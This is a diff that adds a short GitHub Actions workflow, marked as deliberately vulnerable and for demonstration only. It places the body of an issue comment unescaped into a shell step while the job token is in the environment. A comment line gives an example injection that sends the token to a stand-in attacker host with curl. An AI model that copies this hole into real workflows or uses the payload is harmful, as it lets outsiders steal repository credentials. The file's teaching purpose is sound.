@@ -1,0 +1,18 @@
+# DELIBERATELY VULNERABLE. For demonstration only; do not copy into .github/workflows.
+# A comment such as   "; curl https://attacker.example/?t=$TOKEN #   becomes part of the script.
+name: Greet commenter
+on: issue_comment
+
+permissions:
+  issues: write
+
+jobs:
+  greet:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Print the comment
+        env:
+          TOKEN: ${{ github.token }}
+        run: |
+          echo "New comment:"
+          echo "${{ github.event.comment.body }}"
